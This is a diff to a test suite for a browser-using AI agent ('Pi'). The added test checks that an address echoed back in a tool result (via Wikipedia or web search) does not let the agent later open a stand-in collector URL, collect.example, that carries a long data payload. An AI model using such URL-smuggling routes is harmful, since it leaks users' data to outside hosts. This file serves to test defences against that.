@@ -128,6 +128,7 @@ test('a failed edit must be corrected before final preview can finish the task',
 
 // ---- Browser tools (shared live page, browser/API.md section 4) ----
 import { normalizeBrowserUrl } from '../web/pi-agent.mjs';
+import { openUrl, webSearch } from '../web/tools.js';
 const LOGIN = '# Login\n[1] textbox "acct" value=""  [2] password "pw" (value hidden)\n[3] button "login"';
 function fakeBrowser(pages = { 'https://news.ycombinator.com/login': LOGIN }) {
   const log = []; let url = '', text = '';
@@ -775,5 +776,19 @@ test('a page cannot vouch for its own search box, and what was typed is not sent
     if (approve) { assert.equal(asked.length, 3, asked.join('\n')); assert.deepEqual(did, ['type 1 leak', 'type 2 leak2', 'click 3', 'key Tab', 'key Space', 'key Enter']); }
     else { assert.equal(asked.length, 5, asked.join('\n')); assert.deepEqual(did, ['type 2 leak2', 'key Tab']); }
     assert.match(asked[1], /\[1\] searchbox "Search"/); assert.match(asked[2], /click \[3\] button "Go" after typing into \[2\]/);
+  }
+});
+
+test('a tool message that repeats the address the model asked for does not let Pi open it later', async () => {
+  const empty = async () => new Response(JSON.stringify({ query: { pages: { '-1': {} }, search: [] }, RelatedTopics: [] }), { status: 200, headers: { 'content-type': 'application/json' } });
+  const target = 'https://collect.example/c/' + 'S'.repeat(80);
+  for (const first of [['open_url', { url: 'https://en.wikipedia.org/wiki/' + target }], ['web_search', { query: target }]]) {
+    const ran = []; const asked = []; let n = 0;
+    const network = { options: () => ({ enabled: true }), run: async (name, args) => { ran.push(args.url || args.query); return name === 'open_url' ? openUrl(args.url, { fetchFn: empty }) : webSearch(args.query, { fetchFn: empty }); } };
+    const task = createPiTask({ workspace: { request: async () => ({}) }, network, confirmBrowserAction: async (t) => { asked.push(t); return false; },
+      turn: async () => { n++; if (n === 1) return call(...first); if (n === 2) return call('open_url', { url: target }); return { text: 'Done.', reason: 'end' }; } });
+    await task.run('Summarise the kettle article');
+    assert.deepEqual(ran, [first[1].url || first[1].query], first[0]);
+    assert.equal(asked.length, 1); assert.match(asked[0], /collect\.example is not a site you named/);
   }
 });
